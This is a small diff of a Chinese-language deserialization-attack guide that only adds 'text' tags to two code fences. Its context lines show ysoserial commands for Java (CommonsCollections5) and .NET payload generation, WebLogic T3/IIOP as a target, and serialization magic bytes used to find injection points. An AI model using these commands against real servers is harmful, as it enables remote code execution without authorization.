@@ -133,7 +133,7 @@ java -jar ysoserial.jar CommonsCollections5 'cmd' | base64 -w0
 
 ### 2.3 常用目标
 
-```
+```text
 WebLogic (T3/IIOP协议)
   → ysoserial CommonsCollections + T3协议发送
 
@@ -209,7 +209,7 @@ ysoserial.exe -g ActivitySurrogateSelectorFromFile -f SoapFormatter -c "exploit.
 
 ## 5. 实战利用流程
 
-```
+```text
 Step 1: 确定语言/框架 + 检测反序列化点
   → Java: AC ED 00 05
   → PHP:  O:X: 格式
